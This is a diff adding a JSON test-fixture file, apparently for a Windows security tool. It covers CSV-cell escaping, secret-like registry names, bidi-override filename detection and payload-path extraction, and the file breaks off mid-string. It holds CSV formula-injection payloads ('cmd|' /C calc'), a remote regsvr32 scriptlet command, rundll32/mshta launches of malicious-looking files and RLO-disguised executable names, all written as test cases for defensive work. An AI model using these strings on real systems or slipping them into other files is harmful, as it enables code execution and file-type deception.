+    ";\ufeff.\u200e\u00a0\ufe0f"
+   ],
+   "safe": [
+    "<U+0000>0\n;=\u200eU<U+3164><U+0000><U+0000>!",
+    ";<U+FEFF>.\u200e\u00a0\ufe0f"
+   ]
+  },
+  {
+   "cells": [
+    "-1.5",
+    "|\u0000",
+    "B;1;U+",
+    "\u3164\u0000a\n\\=\u2066\"\\;\ufeff\u200d"
+   ],
+   "safe": [
+    "-1.5",
+    "|<U+0000>",
+    "B;1;U+",
+    "<U+3164><U+0000>a\n\\=<U+2066>\"\\;<U+FEFF>\u200d"
+   ]
+  },
+  {
+   "cells": [
+    "+cmd|' /C calc'!A0",
+    "\r<\ufeff\u4e2d\t\u2066B\u4e2d\u00e9\u202e",
+    ";\u200d1"
+   ],
+   "safe": [
+    "'+cmd|' /C calc'!A0",
+    "'\r<<U+FEFF>\u4e2d\t<U+2066>B\u4e2d\u00e9<U+202E>",
+    ";\u200d1"
+   ]
+  },
+  {
+   "cells": [
+    ";a\u2028\u2066\u3000\u001b1\uff0d=\ufffa",
+    "\ufffa\n\u2028a\uff0d\ufe0f\uff1d\u200b",
+    "\ufe0f-\u4e2d",
+    "\ufffa\n\u2028a\uff0d\ufe0f\uff1d\u200b"
+   ],
+   "safe": [
+    ";a<U+2028><U+2066>\u3000<U+001B>1\uff0d=<U+FFFA>",
+    "<U+FFFA>\n<U+2028>a\uff0d\ufe0f\uff1d<U+200B>",
+    "\ufe0f-\u4e2d",
+    "<U+FFFA>\n<U+2028>a\uff0d\ufe0f\uff1d<U+200B>"
+   ]
+  },
+  {
+   "cells": [
+    "\u0085\ufe0f\u3000\u0000-+!",
+    "-1.5",
+    "\u3164\u0000a\n\\=\u2066\"\\;\ufeff\u200d",
+    "+cmd|' /C calc'!A0"
+   ],
+   "safe": [
+    "<U+0085>\ufe0f\u3000<U+0000>-+!",
+    "-1.5",
+    "<U+3164><U+0000>a\n\\=<U+2066>\"\\;<U+FEFF>\u200d",
+    "'+cmd|' /C calc'!A0"
+   ]
+  },
+  {
+   "cells": [
+    "\uff1d7\ufffa7\u001b ",
+    "7\u2028a\u00e9@\ufeff\ufffa\u3164@@\u200b"
+   ],
+   "safe": [
+    "'\uff1d7<U+FFFA>7<U+001B> ",
+    "7<U+2028>a\u00e9@<U+FEFF><U+FFFA><U+3164>@@<U+200B>"
+   ]
+  },
+  {
+   "cells": [
+    "a\u200b\u20637\u00e9\t\ufeff7",
+    "\t",
+    "B7\ufeff\u3000\u3000\u2063",
+    "\\=\\\ufffa\u3164\u00e9\u202d7",
+    "\"quoted\""
+   ],
+   "safe": [
+    "a<U+200B><U+2063>7\u00e9\t<U+FEFF>7",
+    "'\t",
+    "B7<U+FEFF>\u3000\u3000<U+2063>",
+    "\\=\\<U+FFFA><U+3164>\u00e9<U+202D>7",
+    "\"quoted\""
+   ]
+  },
+  {
+   "cells": [
+    "trailing\n",
+    "\r\u007f\ufeff,7B;|\ufeff",
+    "\uff1d7\ufffa7\u001b ",
+    "-\u200e\u200bB\u2028\u0000\ufffa@"
+   ],
+   "safe": [
+    "trailing\n",
+    "'\r<U+007F><U+FEFF>,7B;|<U+FEFF>",
+    "'\uff1d7<U+FFFA>7<U+001B> ",
+    "'-\u200e<U+200B>B<U+2028><U+0000><U+FFFA>@"
+   ]
+  },
+  {
+   "cells": [
+    "a\u200b\u20637\u00e9\t\ufeff7",
+    "|\u0000",
+    "\uff0b1",
+    "1,5"
+   ],
+   "safe": [
+    "a<U+200B><U+2063>7\u00e9\t<U+FEFF>7",
+    "|<U+0000>",
+    "'\uff0b1",
+    "1,5"
+   ]
+  },
+  {
+   "cells": [
+    "\u2028\u001b\u2066@!\u00850\u3000\"|\u202d;",
+    "\u202e\u3000B\ufeff>!\u202d\n\u2028\u3000!",
+    "\u3164"
+   ],
+   "safe": [
+    "<U+2028><U+001B><U+2066>@!<U+0085>0\u3000\"|<U+202D>;",
+    "<U+202E>\u3000B<U+FEFF>>!<U+202D>\n<U+2028>\u3000!",
+    "<U+3164>"
+   ]
+  },
+  {
+   "cells": [
+    "joined\u200d\u200cname",
+    "\t\u0085<\ufeff\u00e9\u0000\ufffa0\\,7",
+    "trailing\n",
+    "\ufe0f-\u4e2d"
+   ],
+   "safe": [
+    "joined\u200d\u200cname",
+    "'\t<U+0085><<U+FEFF>\u00e9<U+0000><U+FFFA>0\\,7",
+    "trailing\n",
+    "\ufe0f-\u4e2d"
+   ]
+  },
+  {
+   "cells": [
+    "\u2028,\u00a0<\\\u0000",
+    ";7+\ufe0f!",
+    "\u3000=1+1",
+    "\uff0b1",
+    "B7\ufeff\u3000\u3000\u2063"
+   ],
+   "safe": [
+    "<U+2028>,\u00a0<\\<U+0000>",
+    ";7+\ufe0f!",
+    "'\u3000=1+1",
+    "'\uff0b1",
+    "B7<U+FEFF>\u3000\u3000<U+2063>"
+   ]
+  },
+  {
+   "cells": [
+    "\u00e9\u3000\u2028\u202e\u202d\"\t\\\u3164",
+    "\ufffa\n,.\u2063",
+    "a\u2063b\u2062c",
+    "0\uff1d0\\\u202d"
+   ],
+   "safe": [
+    "\u00e9\u3000<U+2028><U+202E><U+202D>\"\t\\<U+3164>",
+    "<U+FFFA>\n,.<U+2063>",
+    "a<U+2063>b<U+2062>c",
+    "0\uff1d0\\<U+202D>"
+   ]
+  },
+  {
+   "cells": [
+    "\t=1+1",
+    ">\u00a0\u200e<>0\\ ",
+    "\u2028,\u00a0<\\\u0000"
+   ],
+   "safe": [
+    "'\t=1+1",
+    ">\u00a0\u200e<>0\\ ",
+    "<U+2028>,\u00a0<\\<U+0000>"
+   ]
+  },
+  {
+   "cells": [
+    "\u200d",
+    "<",
+    "\u202d'\uff0d.\u001b\u0000"
+   ],
+   "safe": [
+    "\u200d",
+    "<",
+    "<U+202D>'\uff0d.<U+001B><U+0000>"
+   ]
+  },
+  {
+   "cells": [
+    "@{a=1}",
+    "-",
+    "\u007f"
+   ],
+   "safe": [
+    "'@{a=1}",
+    "'-",
+    "<U+007F>"
+   ]
+  },
+  {
+   "cells": [
+    "\r\u007f\ufeff,7B;|\ufeff",
+    "'",
+    "a,b;c"
+   ],
+   "safe": [
+    "'\r<U+007F><U+FEFF>,7B;|<U+FEFF>",
+    "'",
+    "a,b;c"
+   ]
+  },
+  {
+   "cells": [
+    "\u00a0\u200b",
+    "\u4e2d \"\t",
+    "\r=1+1",
+    "\u2063\u202d\u200b\uff1d\u0085\\"
+   ],
+   "safe": [
+    "\u00a0<U+200B>",
+    "\u4e2d \"\t",
+    "'\r=1+1",
+    "<U+2063><U+202D><U+200B>\uff1d<U+0085>\\"
+   ]
+  },
+  {
+   "cells": [
+    "\u3164\u0000a\n\\=\u2066\"\\;\ufeff\u200d",
+    "0x10",
+    "\\1\ufffa\u001b\u001b\u202e!\u202daU.-",
+    "\uff1d\u007f\ufeff\ufeff\n>\u00a0+\u4e2d\u200d"
+   ],
+   "safe": [
+    "<U+3164><U+0000>a\n\\=<U+2066>\"\\;<U+FEFF>\u200d",
+    "0x10",
+    "\\1<U+FFFA><U+001B><U+001B><U+202E>!<U+202D>aU.-",
+    "'\uff1d<U+007F><U+FEFF><U+FEFF>\n>\u00a0+\u4e2d\u200d"
+   ]
+  },
+  {
+   "cells": [
+    "\r1\ufeff\u00e9",
+    "\u3164'\u2066+",
+    "\r<\ufeff\u4e2d\t\u2066B\u4e2d\u00e9\u202e",
+    "\u00000\n;=\u200eU\u3164\u0000\u0000!"
+   ],
+   "safe": [
+    "'\r1<U+FEFF>\u00e9",
+    "<U+3164>'<U+2066>+",
+    "'\r<<U+FEFF>\u4e2d\t<U+2066>B\u4e2d\u00e9<U+202E>",
+    "<U+0000>0\n;=\u200eU<U+3164><U+0000><U+0000>!"
+   ]
+  },
+  {
+   "cells": [
+    "\\1\ufffa\u001b\u001b\u202e!\u202daU.-",
+    "\u200d",
+    "\uff1d.\t\ufe0f\u200e\u200b'\u0085\u202e<;\u007f",
+    "--"
+   ],
+   "safe": [
+    "\\1<U+FFFA><U+001B><U+001B><U+202E>!<U+202D>aU.-",
+    "\u200d",
+    "'\uff1d.\t\ufe0f\u200e<U+200B>'<U+0085><U+202E><;<U+007F>",
+    "'--"
+   ]
+  },
+  {
+   "cells": [
+    "null\u0000byte",
+    "caf\u00e9.exe",
+    "plain",
+    "\t\u0000'\u2028",
+    "\ufe0f01"
+   ],
+   "safe": [
+    "null<U+0000>byte",
+    "caf\u00e9.exe",
+    "plain",
+    "'\t<U+0000>'<U+2028>",
+    "\ufe0f01"
+   ]
+  },
+  {
+   "cells": [
+    "\u4e2d\u00a0\u202e''>>\t",
+    "\u3164",
+    "-",
+    "\u202d\u3164\u200b\u3164\u200b\u3000\"\ufe0f",
+    "\u2066\u200d\uff0d"
+   ],
+   "safe": [
+    "\u4e2d\u00a0<U+202E>''>>\t",
+    "<U+3164>",
+    "'-",
+    "<U+202D><U+3164><U+200B><U+3164><U+200B>\u3000\"\ufe0f",
+    "<U+2066>\u200d\uff0d"
+   ]
+  },
+  {
+   "cells": [
+    "\u00e9\u2028\u2028\u200b|\u202e\u200e",
+    "\u00a0\u200b",
+    "old\u206aformat\u206f",
+    "@SUM(1+1)*cmd|' /C calc'!A0"
+   ],
+   "safe": [
+    "\u00e9<U+2028><U+2028><U+200B>|<U+202E>\u200e",
+    "\u00a0<U+200B>",
+    "old<U+206A>format<U+206F>",
+    "'@SUM(1+1)*cmd|' /C calc'!A0"
+   ]
+  },
+  {
+   "cells": [
+    "@{a=1}",
+    "heart\u2764\ufe0f.txt",
+    "=1+2",
+    "-"
+   ],
+   "safe": [
+    "'@{a=1}",
+    "heart\u2764\ufe0f.txt",
+    "'=1+2",
+    "'-"
+   ]
+  },
+  {
+   "cells": [
+    "=@.@.",
+    "'",
+    "=1+2\";=1+2"
+   ],
+   "safe": [
+    "'=@.@.",
+    "'",
+    "'=1+2\";=1+2"
+   ]
+  },
+  {
+   "cells": [
+    ",\u001b\uff1d<\u0000\u2063\r\u0000\r;|",
+    "@{a=1}"
+   ],
+   "safe": [
+    ",<U+001B>\uff1d<<U+0000><U+2063>\r<U+0000>\r;|",
+    "'@{a=1}"
+   ]
+  },
+  {
+   "cells": [
+    "\u202e\u3000B\ufeff>!\u202d\n\u2028\u3000!",
+    "a\u200b\u20637\u00e9\t\ufeff7",
+    "joined\u200d\u200cname"
+   ],
+   "safe": [
+    "<U+202E>\u3000B<U+FEFF>>!<U+202D>\n<U+2028>\u3000!",
+    "a<U+200B><U+2063>7\u00e9\t<U+FEFF>7",
+    "joined\u200d\u200cname"
+   ]
+  },
+  {
+   "cells": [
+    "B\u200b,\n\u4e2d\u2063\u001b",
+    "\u202d\uff0d\u2028\u202d!"
+   ],
+   "safe": [
+    "B<U+200B>,\n\u4e2d<U+2063><U+001B>",
+    "<U+202D>\uff0d<U+2028><U+202D>!"
+   ]
+  },
+  {
+   "cells": [
+    "=1+2'\" ;,=1+2",
+    "\u001b\ufe0f\u200e,\u202d",
+    "-ExecutionPolicy Bypass -File x.ps1",
+    "\u00a0\u200b",
+    "-1e5"
+   ],
+   "safe": [
+    "'=1+2'\" ;,=1+2",
+    "<U+001B>\ufe0f\u200e,<U+202D>",
+    "'-ExecutionPolicy Bypass -File x.ps1",
+    "\u00a0<U+200B>",
+    "'-1e5"
+   ]
+  },
+  {
+   "cells": [
+    "\\-\u007f",
+    "\t\u0000'\u2028",
+    "+cmd|' /C calc'!A0",
+    "\ufffa\n\u2028a\uff0d\ufe0f\uff1d\u200b"
+   ],
+   "safe": [
+    "\\-<U+007F>",
+    "'\t<U+0000>'<U+2028>",
+    "'+cmd|' /C calc'!A0",
+    "<U+FFFA>\n<U+2028>a\uff0d\ufe0f\uff1d<U+200B>"
+   ]
+  },
+  {
+   "cells": [
+    "\u05e9\u05dc\u05d5\u05dd.exe",
+    "+49 30 1234",
+    "+\u0085\u3164\u202e\u3164\ufe0f\u3164"
+   ],
+   "safe": [
+    "\u05e9\u05dc\u05d5\u05dd.exe",
+    "'+49 30 1234",
+    "'+<U+0085><U+3164><U+202E><U+3164>\ufe0f<U+3164>"
+   ]
+  }
+ ],
+ "secret": [
+  {
+   "name": "DefaultPassword",
+   "type": "String",
+   "expect": true
+  },
+  {
+   "name": "EnrollmentToken",
+   "type": "String",
+   "expect": true
+  },
+  {
+   "name": "SharedKey",
+   "type": "Binary",
+   "expect": true
+  },
+  {
+   "name": "ApiKey",
+   "type": "String",
+   "expect": true
+  },
+  {
+   "name": "fPromptForPassword",
+   "type": "DWord",
+   "expect": false
+  },
+  {
+   "name": "LocalAccountTokenFilterPolicy",
+   "type": "DWord",
+   "expect": false
+  },
+  {
+   "name": "DisablePasswordReveal",
+   "type": "DWord",
+   "expect": false
+  },
+  {
+   "name": "WUServer",
+   "type": "String",
+   "expect": false
+  },
+  {
+   "name": "PasswordExpiryWarning",
+   "type": "QWord",
+   "expect": false
+  },
+  {
+   "name": "Credentials",
+   "type": "MultiString",
+   "expect": true
+  }
+ ],
+ "bidi": [
+  {
+   "text": "C:\\Users\\bob\\AppData\\Roaming\\photo_high_re\u202egnp.js",
+   "expect": true,
+   "why": "ATT&CK T1036.002 example: displays as photo_high_resj.png"
+  },
+  {
+   "text": "March 25 \u202excod.scr",
+   "expect": true,
+   "why": "ATT&CK T1036.002 example: displays as March 25 rcs.docx"
+  },
+  {
+   "text": "\"C:\\Users\\Public\\invoice\u202efdp.exe\" /q",
+   "expect": true,
+   "why": "override inside a quoted command line"
+  },
+  {
+   "text": "wscript.exe C:\\ProgramData\\rep\u202dort.vbs",
+   "expect": true,
+   "why": "left-to-right override U+202D"
+  },
+  {
+   "text": "name\u202bx",
+   "expect": true,
+   "why": "right-to-left embedding U+202B"
+  },
+  {
+   "text": "name\u202ax\u202c",
+   "expect": true,
+   "why": "left-to-right embedding with pop"
+  },
+  {
+   "text": "doc\u2067x\u2069.exe",
+   "expect": true,
+   "why": "right-to-left isolate U+2067 with pop isolate"
+  },
+  {
+   "text": "doc\u2066x.exe",
+   "expect": true,
+   "why": "left-to-right isolate"
+  },
+  {
+   "text": "doc\u2068x.exe",
+   "expect": true,
+   "why": "first strong isolate"
+  },
+  {
+   "text": "C:\\Windows\\System32\\svchost.exe -k netsvcs",
+   "expect": false,
+   "why": "ordinary command line"
+  },
+  {
+   "text": "C:\\Users\\dana\\\u05de\u05e1\u05de\u05db\u05d9\u05dd\\app.exe",
+   "expect": false,
+   "why": "Hebrew folder name, no controls"
+  },
+  {
+   "text": "C:\\Users\\omar\\\u0645\u0644\u0641.exe",
+   "expect": false,
+   "why": "Arabic file name, no controls"
+  },
+  {
+   "text": "report\u200f.docx",
+   "expect": false,
+   "why": "right-to-left mark U+200F: used in ordinary names, reverses nothing"
+  },
+  {
+   "text": "report\u200e.docx",
+   "expect": false,
+   "why": "left-to-right mark U+200E"
+  },
+  {
+   "text": "zero\u200bwidth.exe",
+   "expect": false,
+   "why": "zero width space: written out when shown, not a direction control"
+  },
+  {
+   "text": "<U+202E>gnp.js",
+   "expect": false,
+   "why": "the nine letters, not the character"
+  },
+  {
+   "text": "caf\u00e9\\\u4e2d\u6587.exe",
+   "expect": false,
+   "why": "accented and CJK names"
+  }
+ ],
+ "payload": [
+  {
+   "cmd": "rundll32.exe C:\\Users\\Public\\evil.dll,Start",
+   "expect": "C:\\Users\\Public\\evil.dll"
+  },
+  {
+   "cmd": "rundll32.exe \"C:\\Program Files\\App\\lib.dll\",Entry 1",
+   "expect": "C:\\Program Files\\App\\lib.dll"
+  },
+  {
+   "cmd": "regsvr32 /s /u /i:http://x/y.sct scrobj.dll",
+   "expect": ""
+  },
+  {
+   "cmd": "wscript.exe //B \"C:\\Users\\a\\AppData\\Roaming\\up date.vbs\"",
+   "expect": "C:\\Users\\a\\AppData\\Roaming\\up date.vbs"
+  },
+  {
+   "cmd": "powershell.exe -ep bypass -File C:\\ProgramData\\run.ps1 -x 1",
+   "expect": "C:\\ProgramData\\run.ps1"
+  },
+  {
+   "cmd": "cmd.exe /c C:\\Windows\\Temp\\a.bat",
+   "expect": "C:\\Windows\\Temp\\a.bat"
+  },
+  {
+   "cmd": "mshta.exe C:\\Users\\Public\\x.hta",
+   "expect": "C:\\Users\\Public\\x.hta"
+  },
+  {
+   "cmd": "cmd.exe /c start \"\" \"C:\\Windows\\System32\\cmd.exe\" /c \\\\srv\\share\\tool.exe -q",
+   "expect": "\\\\srv\\share\\tool.exe"
+  },
+  {
+   "cmd": "msiexec /i \\\\fileserver\\apps\\setup.msi /qn",
+   "expect": "\\\\fileserver\\apps\\setup.msi"
+  },
+  {
+   "cmd": "rundll32.exe shell32.dll,Control_RunDLL C:\\Users\\Public\\panel.cpl",
+   "expect": "C:\\Users\\Public\\panel.cpl"
+  },
+  {
+   "cmd": "cscript.exe C:\\scripts\\a.js,b",
+   "expect": "C:\\scripts\\a.js"
+  },
+  {
+   "cmd": "powershell -c \"& 'C:\\x y\\z.ps1'\"",
+   "expect": ""
+  },
+  {
+   "cmd": "cmd /c echo no payload here",
+   "expect": ""
+  },
+  {
+   "cmd": "rundll32.exe",
+   "expect": ""
+  },
+  {
+   "cmd": "",
+   "expect": ""
+  },
+  {
+   "cmd": "cmd.exe /c C:\\a.exe.config",
+   "expect": ""
+  },
+  {
+   "cmd": "cmd.exe /c \"C:\\dir with.exe\\notes.txt\"",
+   "expect": ""
+  },
+  {
+   "cmd": "wscript C:\\a\\b.vbs C:\\c\\d.js",
+   "expect": "C:\\a\\b.vbs"
+  },
+  {
+   "cmd": "cmd.exe /c C:\\Windows\\System32\\cmd.exe /c C:\\Windows\\System32\\wscript.exe C:\\p\\q.wsf",
+   "expect": "C:\\p\\q.wsf"
+  }
+ ],
+ "limit": [
+  {
+   "text": "",
+   "max": 3,
+   "expect": ""
+  },
+  {
+   "text": "",
+   "max": 10,
+   "expect": ""
+  },
+  {
+   "text": "",
+   "max": 2048,
+   "expect": ""
+  },
+  {
+   "text": "abc",
+   "max": 3,
+   "expect": "abc"
+  },
+  {
+   "text": "abc",
+   "max": 10,
+   "expect": "abc"
+  },
+  {
+   "text": "abc",
+   "max": 2048,
+   "expect": "abc"
+  },
+  {
+   "text": "xxxxxxxxxx",
+   "max": 3,
+   "expect": "xxx ... [7 more characters]"
+  },
+  {
+   "text": "xxxxxxxxxx",
+   "max": 10,
+   "expect": "xxxxxxxxxx"
+  },
+  {
+   "text": "xxxxxxxxxx",
+   "max": 2048,
+   "expect": "xxxxxxxxxx"
+  },
+  {
+   "text": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+   "max": 3,
+   "expect": "xxx ... [2,046 more characters]"
+  },
+  {
+   "text": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+   "max": 10,
+   "expect": "xxxxxxxxxx ... [2,039 more characters]"
+  },
+  {
+   "text": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx